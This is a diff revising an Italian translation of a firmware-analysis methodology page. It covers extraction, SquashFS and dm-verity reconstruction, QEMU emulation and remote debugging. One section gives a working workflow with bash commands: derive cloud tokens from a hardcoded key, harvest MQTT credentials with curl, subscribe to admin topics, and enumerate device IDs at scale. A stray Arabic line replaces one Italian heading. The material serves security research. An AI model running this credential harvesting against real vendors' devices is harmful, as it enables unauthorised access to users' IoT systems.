 0              <seg1_sectors> linear /dev/mmcblk0p2 0
 <seg1_sectors> <seg2_sectors> linear /dev/mmcblk0p4 <tail_start>
 ```
 
-Riproduci esattamente l'aritmetica del codice macchina, inclusi la larghezza degli interi, gli shift e le conversioni delle unità. Per esempio, l'espressione seguente arrotonda per difetto una dimensione in byte al limite di 4 KiB e solo dopo la converte in settori da 512 byte; sostituirla con `p4_bytes // 512` sposta la porzione finale selezionata di `p4_bytes % 4096` ogni volta che la partizione non è allineata a una pagina.<sup>[[9]](#references)</sup>
+Riproduci esattamente l'aritmetica del codice macchina, inclusi la larghezza degli interi, gli shift e le conversioni di unità. Per esempio, l'espressione seguente arrotonda per difetto una dimensione in byte al limite di 4 KiB e solo dopo la converte in settori da 512 byte; sostituirla con `p4_bytes // 512` sposta la parte finale selezionata di `p4_bytes % 4096` ogni volta che la partizione non è allineata a una pagina.<sup>[[9]](#references)</sup>
 
 ```python
 p4_sectors = (p4_bytes >> 12) << 3
@@ -258,11 +258,11 @@ effective_bytes = p4_sectors * 512
 tail_start = effective_bytes - tail_distance
 ```
 
-Ricostruisci un’immagine di analisi piatta copiando gli intervalli nell’ordine della tabella, usando chunk di dimensioni limitate invece di caricare l’intero dump multimediale in memoria. In questo modo eviti anche di creare dispositivi mapper lato host. Mantieni gli offset derivati da GPT, i conteggi dei settori invertiti e la lunghezza risultante dell’output come asserzioni separate.<sup>[[9]](#references)</sup>
+Ricostruisci un'immagine di analisi piatta copiando gli intervalli nell'ordine della tabella, usando blocchi di dimensione limitata invece di caricare in memoria l'intero dump del supporto. In questo modo si evita anche di creare dispositivi mapper sul sistema host. Mantieni gli offset ricavati dalla GPT, i conteggi di settori invertiti e la lunghezza dell'output risultante come asserzioni separate.<sup>[[9]](#references)</sup>
 
-#### Distingui la corruzione da un errore costante di ricostruzione
+#### <span class="translation-source-anchor" id="distinguish-corruption-from-a-constant-reconstruction-error"></span>Distinguere la corruzione da un errore costante di ricostruzione
 
-Per SquashFS, controlla il magic `hsqs` e decodifica il campo little-endian a 64 bit `bytes_used` all’offset 40 del superblock prima di eseguire `unsquashfs`. Se l’estrazione fallisce in diverse strutture non correlate, cerca in un’ampia finestra attorno alle posizioni previste e richiedi candidati strutturali solidi: un blocco di metadati decomprimibile, diverse voci di directory valide consecutive, campi inode plausibili, un inode root coerente con il numero di inode oppure una struttura di metadati di integrità valida. Una singola corrispondenza del magic non è sufficiente.<sup>[[9]](#references)</sup>
+Per SquashFS, controlla il magic `hsqs` e decodifica il campo little-endian a 64 bit `bytes_used` all'offset 40 del superblocco prima di eseguire `unsquashfs`. Se l'estrazione non riesce in diverse strutture non correlate, cerca in un'ampia finestra attorno alle posizioni previste e richiedi candidati strutturali solidi: un blocco di metadati decomprimibile, diverse voci di directory valide consecutive, campi inode plausibili, un inode root coerente con il conteggio degli inode oppure una struttura di metadati d'integrità valida. Un solo magic match non è sufficiente.<sup>[[9]](#references)</sup>
 
 ```python
 import struct
@@ -275,19 +275,19 @@ nominal_end = (bytes_used + 4095) & ~4095
 print(hex(bytes_used), hex(nominal_end))
 ```
 
-Quando lo stesso delta firmato rende valide strutture indipendenti, ad esempio i metadati di una directory e un record verity, la causa più probabile è un errore sistematico nell'inizio del segmento, non byte mancanti. Torna ai calcoli invertiti e cerca resti scartati, problemi di signedness, overflow o arrotondamenti a settori/pagine prima di tentare il recupero di file orfani o di modificare i metadati del filesystem.<sup>[[9]](#references)</sup>
+Quando lo stesso delta con segno rende valide strutture indipendenti — per esempio, i metadati di una directory e un record verity — la causa probabile è un errore sistematico nell’inizio del segmento, non la mancanza di byte. Tornate all’aritmetica invertita e cercate resti scartati, problemi di segno, overflow o arrotondamenti a settori/pagine prima di tentare il recupero di elementi orfani o di modificare i metadati del filesystem.<sup>[[9]](#references)</sup>
 
-Infine, mantieni separati i confini di protezione: i volumi LUKS con chiavi sigillate nel TPM proteggono la riservatezza dei dati, mentre una mappatura dm-verity firmata protegge l'integrità del root filesystem. Un TPM software non recupera una chiave sigillata nel TPM fisico originale, e avviare un SquashFS modificato tramite un init destinato solo alla ricerca, che omette la verifica verity, non ne falsifica la firma né viola dm-verity.<sup>[[9]](#references)</sup>
+Infine, mantenete distinti i confini di protezione: i volumi LUKS sigillati al TPM proteggono la riservatezza dei dati, mentre una mappatura dm-verity firmata protegge l’integrità del filesystem root. Un TPM software non recupera una chiave sigillata al TPM fisico originale, e avviare uno SquashFS modificato tramite un init di sola ricerca che omette la verifica verity non falsifica la sua firma né aggira dm-verity.<sup>[[9]](#references)</sup>
 
-## Analisi del firmware
+## <span class="translation-source-anchor" id="analyzing-firmware"></span>Analisi del firmware
 
-Una volta ottenuto il firmware, è essenziale esaminarlo per comprenderne la struttura e le potenziali vulnerabilità. Questo processo prevede l'utilizzo di vari strumenti per analizzare ed estrarre dati utili dall'immagine del firmware.
+Una volta ottenuto il firmware, è essenziale esaminarlo per comprenderne la struttura e individuare potenziali vulnerabilità. Questo processo prevede l’uso di vari strumenti per analizzare ed estrarre dati utili dall’immagine del firmware.
 
-### Strumenti per l'analisi iniziale
+### <span class="translation-source-anchor" id="initial-analysis-tools"></span>Strumenti per l’analisi iniziale
 
-Per ulteriori strumenti e letture sull'analisi del firmware, consulta la [sezione firmware di Strumenti e risorse di terze parti](../../generic-methodologies-and-resources/third-party-tools-and-resources.md#firmware).
+Per altri strumenti e letture sull’analisi del firmware, consultate la [sezione firmware di Third-Party Tools and Resources](../../generic-methodologies-and-resources/third-party-tools-and-resources.md#firmware).
 
-Di seguito è fornito un insieme di comandi per l'ispezione iniziale del file binario (indicato come `<bin>`). Questi comandi aiutano a identificare i tipi di file, estrarre stringhe, analizzare dati binari e comprendere i dettagli delle partizioni e dei filesystem:
+Sono disponibili una serie di comandi per l’ispezione iniziale del file binario (indicato come `<bin>`). Questi comandi aiutano a identificare i tipi di file, estrarre stringhe, analizzare dati binari e comprendere i dettagli delle partizioni e dei filesystem:
 
 ```bash
 file <bin>
@@ -298,13 +298,13 @@ hexdump -C <bin> | head #useful for finding signatures in the header
 fdisk -lu <bin> #lists partitions and filesystems, if there are multiple
 ```
 
-Per valutare lo stato della crittografia dell’immagine, si controlla l’**entropia** con `binwalk -E <bin>`. Una bassa entropia suggerisce l’assenza di crittografia, mentre un’alta entropia indica una possibile crittografia o compressione.
+Per valutare lo stato di cifratura dell’immagine, si controlla l’**entropia** con `binwalk -E <bin>`. Una bassa entropia suggerisce l’assenza di cifratura, mentre un’alta entropia indica una possibile cifratura o compressione.
 
 Per estrarre i **file incorporati**, si consigliano strumenti e risorse come la documentazione **file-data-carving-recovery-tools** e **binvis.io** per l’ispezione dei file.
 
-### Estrazione del filesystem
+### <span class="translation-source-anchor" id="extracting-the-filesystem"></span>Estrazione del filesystem
 
-Con `binwalk -ev <bin>`, di solito è possibile estrarre il filesystem, spesso in una directory denominata in base al tipo di filesystem (ad es. squashfs, ubifs). Tuttavia, quando **binwalk** non riesce a riconoscere il tipo di filesystem a causa della mancanza di magic bytes, è necessario procedere con l’estrazione manuale. Questa consiste nell’usare `binwalk` per individuare l’offset del filesystem, quindi il comando `dd` per estrarre il filesystem:
+Con `binwalk -ev <bin>`, di solito è possibile estrarre il filesystem, spesso in una directory il cui nome corrisponde al tipo di filesystem (ad es. squashfs, ubifs). Tuttavia, quando **binwalk** non riesce a riconoscere il tipo di filesystem a causa dell’assenza dei byte magic, è necessario procedere all’estrazione manualmente. Si usa `binwalk` per individuare l’offset del filesystem, quindi si impiega il comando `dd` per estrarlo:
 
 ```bash
 $ binwalk DIR850L_REVB.bin
@@ -312,64 +312,64 @@ $ binwalk DIR850L_REVB.bin
 $ dd if=DIR850L_REVB.bin bs=1 skip=1704084 of=dir.squashfs
 ```
 
-Successivamente, a seconda del tipo di filesystem (ad es., squashfs, cpio, jffs2, ubifs), si usano comandi diversi per estrarne manualmente i contenuti.
+Successivamente, a seconda del tipo di filesystem (ad es. squashfs, cpio, jffs2, ubifs), si usano comandi diversi per estrarne manualmente i contenuti.
 
-### Analisi del filesystem
+### <span class="translation-source-anchor" id="filesystem-analysis"></span>Analisi del filesystem
 
-Una volta estratto il filesystem, inizia la ricerca di vulnerabilità. Si presta attenzione ai demoni di rete non sicuri, alle credenziali hardcoded, agli endpoint API, alle funzionalità dei server di aggiornamento, al codice non compilato, agli script di avvio e ai binari compilati da analizzare offline.
+Una volta estratto il filesystem, inizia la ricerca di falle di sicurezza. Si presta attenzione a demoni di rete non sicuri, credenziali codificate in modo permanente, endpoint API, funzionalità dei server di aggiornamento, codice non compilato, script di avvio e binari compilati da analizzare offline.
 
-Tra le **posizioni** e gli **elementi chiave** da esaminare ci sono:
+Tra le **posizioni chiave** e gli **elementi** da esaminare figurano:
 
-- **etc/shadow** e **etc/passwd** per le credenziali degli utenti
+- **etc/shadow** e **etc/passwd** per le credenziali utente
 - Certificati e chiavi SSL in **etc/ssl**
-- File di configurazione e script per individuare potenziali vulnerabilità
-- Binari embedded da analizzare ulteriormente
+- File di configurazione e script, per individuare potenziali vulnerabilità
+- Binari incorporati da sottoporre a ulteriori analisi
 - Server web e binari comuni dei dispositivi IoT
 
-Diversi strumenti aiutano a individuare informazioni sensibili e vulnerabilità all'interno del filesystem:
+Diversi strumenti aiutano a individuare informazioni sensibili e vulnerabilità nel filesystem:
 
-- [**LinPEAS**](https://github.com/carlospolop/PEASS-ng) e [**Firmwalker**](https://github.com/craigz28/firmwalker) per la ricerca di informazioni sensibili
-- [**The Firmware Analysis and Comparison Tool (FACT)**](https://github.com/fkie-cad/FACT_core) per un'analisi completa del firmware
-- [**FwAnalyzer**](https://github.com/cruise-automation/fwanalyzer), [**ByteSweep**](https://gitlab.com/bytesweep/bytesweep), [**ByteSweep-go**](https://gitlab.com/bytesweep/bytesweep-go) ed [**EMBA**](https://github.com/e-m-b-a/emba) per l'analisi statica e dinamica
+- [**LinPEAS**](https://github.com/carlospolop/PEASS-ng) e [**Firmwalker**](https://github.com/craigz28/firmwalker) per cercare informazioni sensibili
+- [**The Firmware Analysis and Comparison Tool (FACT)**](https://github.com/fkie-cad/FACT_core) per un’analisi completa del firmware
+- [**FwAnalyzer**](https://github.com/cruise-automation/fwanalyzer), [**ByteSweep**](https://gitlab.com/bytesweep/bytesweep), [**ByteSweep-go**](https://gitlab.com/bytesweep/bytesweep-go), e [**EMBA**](https://github.com/e-m-b-a/emba) per l’analisi statica e dinamica
 
-### Controlli di sicurezza sui binari compilati
+### <span class="translation-source-anchor" id="security-checks-on-compiled-binaries"></span>Controlli di sicurezza sui binari compilati
 
-Sia il codice sorgente sia i binari compilati presenti nel filesystem devono essere esaminati attentamente alla ricerca di vulnerabilità. Strumenti come **checksec.sh** per i binari Unix e **PESecurity** per quelli Windows aiutano a individuare binari privi di protezioni che potrebbero essere sfruttati.
+Sia il codice sorgente che i binari compilati presenti nel filesystem devono essere esaminati per individuare vulnerabilità. Strumenti come **checksec.sh** per i binari Unix e **PESecurity** per quelli Windows aiutano a identificare i binari non protetti che potrebbero essere sfruttati.
 
-## Recupero della configurazione cloud e delle credenziali MQTT tramite token URL derivati
+## <span class="translation-source-anchor" id="harvesting-cloud-config-and-mqtt-credentials-via-derived-url-tokens"></span>Raccolta della configurazione cloud e delle credenziali MQTT tramite token URL derivati
 
-Molti hub IoT recuperano la configurazione specifica del dispositivo da un endpoint cloud simile a:<sup>[[5]](#references)</sup>
+Molti hub IoT recuperano la configurazione specifica di ciascun dispositivo da un endpoint cloud simile a:<sup>[[5]](#references)</sup>
 
 - `https://<api-host>/pf/<deviceId>/<token>`
 
-Durante l'analisi del firmware potresti scoprire che `<token>` viene derivato localmente dall'ID del dispositivo usando un segreto hardcoded, ad esempio:
+Durante l’analisi del firmware potresti scoprire che `<token>` viene derivato localmente dall’ID del dispositivo usando un segreto hardcoded, ad esempio:
 
-- token = MD5( deviceId || STATIC_KEY ) e rappresentato come esadecimale maiuscolo
+- token = MD5( deviceId || STATIC_KEY ) e rappresentato in esadecimale maiuscolo
 
-Questo design consente a chiunque conosca un deviceId e la STATIC_KEY di ricostruire l'URL e recuperare la configurazione cloud, che spesso rivela credenziali MQTT in testo semplice e prefissi dei topic.
+Questo progetto consente a chiunque conosca un deviceId e lo STATIC_KEY di ricostruire l’URL e recuperare la configurazione cloud, che spesso rivela credenziali MQTT in testo non crittografato e prefissi di topic.
 
-Procedura pratica:
+سير عمل عملي:
 
-1) Estrai il deviceId dai log di avvio UART
+1) Estrai deviceId dai log di avvio UART
 
-- Collega un adattatore UART a 3,3 V (TX/RX/GND) e acquisisci i log:
+- Collega un adattatore UART da 3,3 V (TX/RX/GND) e acquisisci i log:
 
 ```bash
 picocom -b 115200 /dev/ttyUSB0
 ```
 
-- Cerca le righe che stampano lo schema dell'URL di configurazione cloud e l'indirizzo del broker, ad esempio:
+- Cerca le righe che mostrano il modello dell’URL di configurazione cloud e l’indirizzo del broker, ad esempio:
 
 ```
 Online Config URL https://api.vendor.tld/pf/<deviceId>/<token>
 MQTT: mqtt://mq-gw.vendor.tld:8001
 ```
 
-2) Recuperare STATIC_KEY e l’algoritmo del token dal firmware
+2) Recupera STATIC_KEY e l’algoritmo del token dal firmware
 
-- Caricare i binari in Ghidra/radare2 e cercare il percorso di configurazione ("/pf/") o l’uso di MD5.
-- Confermare l’algoritmo (ad es., MD5(deviceId||STATIC_KEY)).
-- Derivare il token in Bash e convertire il digest in maiuscolo:
+- Carica i binari in Ghidra/radare2 e cerca il percorso di configurazione ("/pf/") o l’uso di MD5.
+- Conferma l’algoritmo (ad es. MD5(deviceId||STATIC_KEY)).
+- Deriva il token in Bash e converti il digest in maiuscolo:
 
 ```bash
 DEVICE_ID="d88b00112233"
@@ -377,9 +377,9 @@ STATIC_KEY="cf50deadbeefcafebabe"
 printf "%s" "${DEVICE_ID}${STATIC_KEY}" | md5sum | awk '{print toupper($1)}'
 ```
 
-3) Raccogliere la configurazione cloud e le credenziali MQTT
+3) Raccogli la configurazione cloud e le credenziali MQTT
 
-- Componi l'URL e scarica il JSON con curl; analizzalo con jq per estrarre i segreti:
+- Componi l’URL e recupera il JSON con curl; analizzalo con jq per estrarre i segreti:
 
 ```bash
 API_HOST="https://api.vendor.tld"
@@ -388,9 +388,9 @@ curl -sS "$API_HOST/pf/${DEVICE_ID}/${TOKEN}" | jq .
 # Fields often include: mqtt host/port, clientId, username, password, topic prefix (tpkfix)
 ```
 
-4) Sfrutta MQTT in chiaro e ACL deboli per i topic (se presenti)
+4) Sfrutta MQTT in testo non crittografato e ACL deboli sui topic (se presenti)
 
-- Usa le credenziali recuperate per iscriverti ai topic di manutenzione e cercare eventi sensibili:
+- Usa le credenziali recuperate per iscriverti agli argomenti di manutenzione e cercare eventi sensibili:
 
 ```bash
 mosquitto_sub -h <broker> -p <port> -V mqttv311 \
@@ -398,10 +398,10 @@ mosquitto_sub -h <broker> -p <port> -V mqttv311 \
   -t "<topic_prefix>/<deviceId>/admin" -v
 ```
 
-5) Enumerare gli ID dei dispositivi prevedibili (su larga scala, con autorizzazione)
+5) Enumera gli ID prevedibili dei dispositivi (su larga scala, con autorizzazione)
 
-- Molti ecosistemi incorporano byte OUI/prodotto/tipo del vendor seguiti da un suffisso sequenziale.
-- È possibile iterare sugli ID candidati, ricavare token e recuperare configurazioni in modo programmatico:
+- Molti ecosistemi incorporano byte OUI del produttore, del prodotto e del tipo, seguiti da un suffisso sequenziale.
+- Puoi provare gli ID candidati, ricavare i token e recuperare le configurazioni a livello di codice:
 
 ```bash
 API_HOST="https://api.vendor.tld"; STATIC_KEY="cf50deadbeef"; PREFIX="d88b1603" # OUI+type
@@ -413,18 +413,19 @@ done
 ```
 
 Note
-- Ottieni sempre un’autorizzazione esplicita prima di tentare un’enumerazione massiva.
-- Quando possibile, preferisci l’emulazione o l’analisi statica per recuperare i segreti senza modificare l’hardware target.
+- Ottieni sempre un'autorizzazione esplicita prima di tentare un'enumerazione di massa.
+- Quando possibile, preferisci l'emulazione o l'analisi statica per recuperare i segreti senza modificare l'hardware bersaglio.
 
-Il processo di emulazione del firmware consente l’**analisi dinamica** del funzionamento di un dispositivo o di un singolo programma. Questo approccio può presentare difficoltà legate alle dipendenze dall’hardware o dall’architettura, ma trasferire il filesystem root o specifici binari su un dispositivo con architettura e endianness corrispondenti, come un Raspberry Pi, oppure su una macchina virtuale preconfigurata, può facilitare ulteriori test.
 
-### Emulazione di singoli binari
+Il processo di emulazione del firmware consente l'**analisi dinamica** del funzionamento di un dispositivo o di un singolo programma. Questo approccio può presentare difficoltà dovute alle dipendenze dall'hardware o dall'architettura, ma trasferire il file system root o specifici binari su un dispositivo con architettura e ordine dei byte corrispondenti, come un Raspberry Pi, o su una macchina virtuale preconfigurata, può agevolare ulteriori test.
 
-Per esaminare singoli programmi, è fondamentale identificare l’endianness e l’architettura della CPU del programma.
+### <span class="translation-source-anchor" id="emulating-individual-binaries"></span>Emulazione di singoli binari
 
-#### Esempio con architettura MIPS
+Per esaminare singoli programmi, è fondamentale identificare l'ordine dei byte e l'architettura della CPU del programma.
 
-Per emulare un binario con architettura MIPS, si può usare il comando:
+#### <span class="translation-source-anchor" id="example-with-mips-architecture"></span>Esempio con architettura MIPS
+
+Per emulare un binario per architettura MIPS, si può usare il comando:
 
 ```bash
 file ./squashfs-root/bin/busybox
@@ -436,36 +437,36 @@ E per installare gli strumenti di emulazione necessari:
 sudo apt-get install qemu qemu-user qemu-user-static qemu-system-arm qemu-system-mips qemu-system-x86 qemu-utils
 ```
 
-Per MIPS (big-endian), si usa `qemu-mips`; per i binari little-endian, si può usare `qemu-mipsel`.
+Per MIPS (big-endian) si usa `qemu-mips`, mentre per i binari little-endian si può usare `qemu-mipsel`.
 
-#### Emulazione dell'architettura ARM
+#### <span class="translation-source-anchor" id="arm-architecture-emulation"></span>Emulazione dell'architettura ARM
 
 Per i binari ARM, il processo è simile: per l'emulazione si utilizza l'emulatore `qemu-arm`.
 
-### Emulazione dell'intero sistema
+### <span class="translation-source-anchor" id="full-system-emulation"></span>Emulazione dell'intero sistema
 
-Strumenti come [Firmadyne](https://github.com/firmadyne/firmadyne), [Firmware Analysis Toolkit](https://github.com/attify/firmware-analysis-toolkit) e altri consentono l'emulazione completa del firmware, automatizzando il processo e supportando l'analisi dinamica.
+Strumenti come [Firmadyne](https://github.com/firmadyne/firmadyne), [Firmware Analysis Toolkit](https://github.com/attify/firmware-analysis-toolkit) e altri consentono di emulare interi firmware, automatizzando il processo e agevolando l'analisi dinamica.
 
-### Ricostruzione dei filesystem root suddivisi e verificati per l'emulazione
+### <span class="translation-source-anchor" id="reconstructing-split-and-verified-root-filesystems-for-emulation"></span>Ricostruire file system root suddivisi e verificati per l'emulazione
 
-Se un superblocco SquashFS è leggibile, ma gli offset di inode, directory o tabella dei frammenti sono impossibili, non applicare subito patch a `unsquashfs`. Effettua il reverse engineering del binario di avvio iniziale e riproduci il grafo dei dispositivi a blocchi che crea: i sistemi embedded possono esporre una partizione root nominale, ma costruire il filesystem effettivo con una mappatura `dm-linear` che aggiunge settori presi in prestito da un'altra partizione. I controlli del solo superblocco possono avere esito positivo anche quando tutti i blocchi di metadati successivi sono spostati.<sup>[[11]](#references)</sup>
+Se il superblocco SquashFS è leggibile ma gli offset degli inode, delle directory o della tabella dei frammenti sono impossibili, non modificare subito `unsquashfs`. Analizza il binario di avvio iniziale e riproduci il grafo dei dispositivi a blocchi che crea: i sistemi embedded possono esporre una partizione root nominale, ma costruire il file system reale con una mappatura `dm-linear` che aggiunge settori presi in prestito da un'altra partizione. I controlli limitati al superblocco possono riuscire anche quando tutti i blocchi di metadati successivi sono dislocati.<sup>[[11]](#references)</sup>
 
-Mantieni esattamente l'aritmetica del firmware. In particolare, identifica se le lunghezze sono espresse in byte, settori da 512 byte o pagine da 4 KiB; riproduci gli shift e le troncature nell'ordine originale; e considera le regioni finali dipendenti dal banco nei layout A/B. Ad esempio, `(partition_bytes >> 12) << 3` prima tronca a un limite di 4 KiB e solo dopo esprime il risultato in settori da 512 byte; sostituirlo con `partition_bytes // 512` può spostare l'estensione aggiunta di alcuni kilobyte e corrompere tutte le tabelle SquashFS successive.<sup>[[11]](#references)</sup>
+Mantieni esattamente l’aritmetica del firmware. In particolare, determina se le lunghezze sono espresse in byte, settori da 512 byte o pagine da 4 KiB; riproduci shift e troncamenti nel loro ordine originale e tieni conto delle regioni finali dipendenti dal banco nei layout A/B. Ad esempio, `(partition_bytes >> 12) << 3` prima tronca al limite di 4 KiB e solo in seguito esprime il risultato in settori da 512 byte; sostituirlo con `partition_bytes // 512` può spostare l’estensione aggiunta di alcuni kilobyte e corrompere tutte le tabelle SquashFS successive.<sup>[[11]](#references)</sup>
 
-Un flusso di convalida utile è:<sup>[[11]](#references)</sup>
+Un flusso di lavoro utile per la convalida è:<sup>[[11]](#references)</sup>
 
-1. Ricava dal binario del verifier/init il dispositivo sorgente, il settore iniziale e la lunghezza di ogni segmento `dm-linear`.
-2. Concatena o mappa le estensioni senza modificarne le modalità di allineamento.
-3. Se l'estrazione continua a non riuscire, cerca solo in una piccola finestra attorno al confine previsto e richiedi diverse strutture di metadati valide consecutive, invece di accettare unicamente un superblocco plausibile.
-4. Esegui `unsquashfs` senza modifiche sull'immagine ricostruita; la corretta esplorazione di tutte le directory e dei frammenti è una prova più solida di `unsquashfs -stat`.
+1. Ricava dal binario del verificatore/init il dispositivo sorgente, il settore iniziale e la lunghezza di ogni segmento `dm-linear`.
+2. Concatena o mappa le estensioni senza modificarne la semantica di allineamento.
+3. Se l’estrazione continua a non riuscire, cerca solo in una piccola finestra attorno al limite previsto e richiedi diverse strutture di metadati valide consecutive, invece di accettare un superblocco soltanto plausibile.
+4. Esegui un `unsquashfs` non modificato sull’immagine ricostruita; attraversare correttamente tutte le directory e i frammenti costituisce una prova più solida di `unsquashfs -stat`.
 
-#### Sostituzione di dm-verity controllata dall'analista
+#### <span class="translation-source-anchor" id="analyst-controlled-dm-verity-replacement"></span>Sostituzione di dm-verity controllata dall’analista
 
-Quando l'analista controlla il kernel QEMU, l'initramfs e i dischi virtuali, è possibile avviare una root modificata sostituendo il PID 1 di verifica del vendor con un piccolo init collegato staticamente. Si tratta di una **lab boot-chain substitution**, non di una violazione di dm-verity, della sua firma RSA, di Secure Boot o di una chiave sigillata tramite TPM.<sup>[[11]](#references)</sup>
+Quando l’analista controlla il kernel QEMU, l’initramfs e i dischi virtuali, è possibile avviare un root modificato sostituendo il PID 1 di verifica del produttore con un piccolo init collegato staticamente. Si tratta di una **sostituzione della catena di avvio in laboratorio**, non di una violazione di dm-verity, della sua firma RSA, di Secure Boot o di una chiave sigillata nel TPM.<sup>[[11]](#references)</sup>
 
-L'init sostitutivo dovrebbe riprodurre le parti operative del percorso di avvio originale: montare `devtmpfs`, chiamare `setsid()`, collegare `/dev/console` ai file descriptor 0–2, montare `/proc` e `/sys`, attendere il dispositivo a blocchi fornito, montare la root modificata in sola lettura, scollegare i pseudo-filesystem della vecchia root, spostare il nuovo mount su `/`, eseguire `chroot` e `execve()` dell'`/sbin/init` originale del firmware. Scollegare `/dev`, `/proc` e `/sys` **prima** di `MS_MOVE` evita di scollegare accidentalmente i punti di mount appartenenti alla nuova root.<sup>[[11]](#references)</sup>
+L’init sostitutivo dovrebbe riprodurre le parti operative del percorso di avvio originale: montare `devtmpfs`, chiamare `setsid()`, collegare `/dev/console` ai descrittori di file 0–2, montare `/proc` e `/sys`, attendere il dispositivo a blocchi fornito, montare in sola lettura il root modificato, smontare i pseudo-filesystem del vecchio root, spostare il nuovo mount su `/`, eseguire `chroot` e `execve()` dell’originale `/sbin/init` del firmware. Smontare `/dev`, `/proc` e `/sys` **prima** di `MS_MOVE` evita di smontare accidentalmente punti di mount appartenenti al nuovo root.<sup>[[11]](#references)</sup>
 
-Mantieni lo stato modificabile del dispositivo separato dalla root immutabile modificata. Un overlay qcow2 può conservare lo stato LVM del disco originale, mentre un secondo disco virtio in sola lettura fornisce lo SquashFS modificato:<sup>[[11]](#references)</sup>
+Tieni lo stato mutabile del dispositivo separato dal root immutabile modificato. Un overlay qcow2 può preservare lo stato LVM del disco originale, mentre un secondo disco virtio in sola lettura fornisce il filesystem SquashFS modificato:<sup>[[11]](#references)</sup>
 
 ```bash
 qemu-img create -f qcow2 -F raw -b emmc.raw overlay.qcow2
@@ -475,9 +476,9 @@ qemu-system-x86_64 ... -kernel bzImage -initrd custom-initramfs.cpio.gz \
   -drive if=virtio,format=raw,readonly=on,file=rootfs-edited.squashfs
 ```
 
-#### Debug dello stato dell’immagine offline
+#### <span class="translation-source-anchor" id="offline-image-state-debugging"></span>Debug dello stato dell’immagine offline
 
-Ispeziona lo stato persistente al di fuori del guest quando avvii lenti, script di avvio distruttivi o log della console inaffidabili rendono difficile individuare il problema. Non collegare mai un overlay usato da una VM in esecuzione; esponilo con `qemu-nbd`, limita il rilevamento LVM alla partizione NBD prevista e disattiva il volume group prima di disconnetterlo.<sup>[[11]](#references)</sup>
+Esamina lo stato persistente al di fuori della macchina guest quando avvii lenti, script di avvio distruttivi o log della console inaffidabili rendono difficile individuare il problema. Non collegare mai un overlay usato da una VM in esecuzione; esponilo con `qemu-nbd`, limita il rilevamento LVM alla partizione NBD prevista e disattiva il gruppo di volumi prima di disconnetterlo.<sup>[[11]](#references)</sup>
 
 ```bash
 sudo modprobe nbd max_part=16
@@ -488,17 +489,17 @@ sudo vgchange -an VG_NAME
 sudo qemu-nbd --disconnect /dev/nbd0
 ```
 
-Per isolare i guasti in modo ripetibile, scrivi file marker con timestamp su un volume scrivibile stabile e verificali offline; `/dev/kmsg`, le FIFO e le console temporanee possono produrre falsi negativi a causa del rate limiting o dell’arresto prematuro del processo. Prima di modificare codice non correlato, confronta anche le interfacce esatte tra i vari livelli: `uname -r` rispetto a `/lib/modules/`, le funzionalità ext4 su disco rispetto alla configurazione del kernel e la generazione di `libGL` di Mesa rispetto all’ABI del driver DRI e ai nomi dei driver derivati dal PCI. Un componente può essere presente e persino essere caricato correttamente con `dlopen()`, ma restare inutilizzabile perché il componente che lo usa si aspetta un ABI diverso.<sup>[[11]](#references)</sup>
+Per isolare i guasti in modo ripetibile, scrivi file di marcatura con timestamp su un volume scrivibile stabile e verificane la presenza offline; `/dev/kmsg`, le FIFO e le console temporanee possono produrre falsi negativi a causa della limitazione della frequenza o della terminazione prematura di un processo. Inoltre, confronta le interfacce esatte tra i diversi livelli prima di modificare codice non correlato: `uname -r` rispetto a `/lib/modules/`, le funzionalità ext4 su disco rispetto alla configurazione del kernel e la generazione di Mesa `libGL` rispetto all’ABI del driver DRI e ai nomi dei driver derivati dal PCI. Un componente può essere presente e persino essere caricato correttamente con `dlopen()`, ma restare inutilizzabile perché il componente che lo usa si aspetta un’ABI diversa.<sup>[[11]](#references)</sup>
 
-## Analisi dinamica nella pratica
+## <span class="translation-source-anchor" id="dynamic-analysis-in-practice"></span>Analisi dinamica in pratica
 
-In questa fase, per l’analisi si usa un ambiente di dispositivo reale o emulato. È essenziale mantenere l’accesso alla shell del sistema operativo e al filesystem. L’emulazione potrebbe non riprodurre perfettamente le interazioni con l’hardware, rendendo talvolta necessario riavviarla. L’analisi dovrebbe esaminare nuovamente il filesystem, sfruttare le pagine web e i servizi di rete esposti ed esplorare le vulnerabilità del bootloader. I test di integrità del firmware sono fondamentali per individuare potenziali vulnerabilità dovute a backdoor.
+A questo punto, per l’analisi si utilizza un ambiente con dispositivo reale o emulato. È essenziale mantenere l’accesso alla shell del sistema operativo e al filesystem. L’emulazione potrebbe non riprodurre perfettamente le interazioni hardware, rendendo necessario riavviarla occasionalmente. L’analisi dovrebbe esaminare nuovamente il filesystem, sfruttare le pagine Web e i servizi di rete esposti ed esplorare le vulnerabilità del bootloader. I test di integrità del firmware sono fondamentali per identificare potenziali vulnerabilità dovute a backdoor.
 
-## Tecniche di analisi runtime
+## <span class="translation-source-anchor" id="runtime-analysis-techniques"></span>Tecniche di analisi dinamica
 
-L’analisi runtime consiste nell’interagire con un processo o un binario nel suo ambiente operativo, usando strumenti come gdb-multiarch, Frida e Ghidra per impostare breakpoint e individuare vulnerabilità tramite fuzzing e altre tecniche.
+L’analisi dinamica consiste nell’interagire con un processo o un binario nel suo ambiente operativo, utilizzando strumenti come gdb-multiarch, Frida e Ghidra per impostare breakpoint e identificare vulnerabilità tramite fuzzing e altre tecniche.
 
-Per i target embedded privi di un debugger completo, **copia sul dispositivo un `gdbserver` collegato staticamente** e collegati da remoto:<sup>[[6]](#references)</sup>
+Per i dispositivi embedded privi di un debugger completo, **copia un `gdbserver` collegato staticamente** sul dispositivo e collegati da remoto:<sup>[[6]](#references)</sup>
 
 ```bash
 # On device
@@ -511,101 +512,101 @@ gdb-multiarch /path/to/targetd
 target remote <device-ip>:1234
 ```
 
-### Mappatura dei messaggi Zigbee / radio-co-processor
+### <span class="translation-source-anchor" id="zigbee--radio-co-processor-message-mapping"></span>Mappatura dei messaggi Zigbee / coprocessore radio
 
-Negli hub IoT, lo stack RF è spesso suddiviso tra un **radio MCU** e un processo Linux in userland. Un flusso di lavoro utile consiste nel mappare il percorso:<sup>[[8]](#references)</sup>
+Negli hub IoT, lo stack RF è spesso suddiviso tra un **MCU radio** e un processo in spazio utente Linux. Un flusso di lavoro utile consiste nel mappare il percorso:<sup>[[8]](#references)</sup>
 
-1. **Frame RF** trasmesso via etere
-2. **Parser lato controller** sul radio MCU
-3. **Protocollo seriale/UART testuale o TLV** inoltrato a Linux (ad esempio `/dev/tty*`)
-4. **Dispatcher dell'applicazione** nel daemon principale
-5. **Handler / state machine specifici del protocollo**
+1. **Frame RF** trasmesso via radio
+2. **Parser lato controller** sull’MCU radio
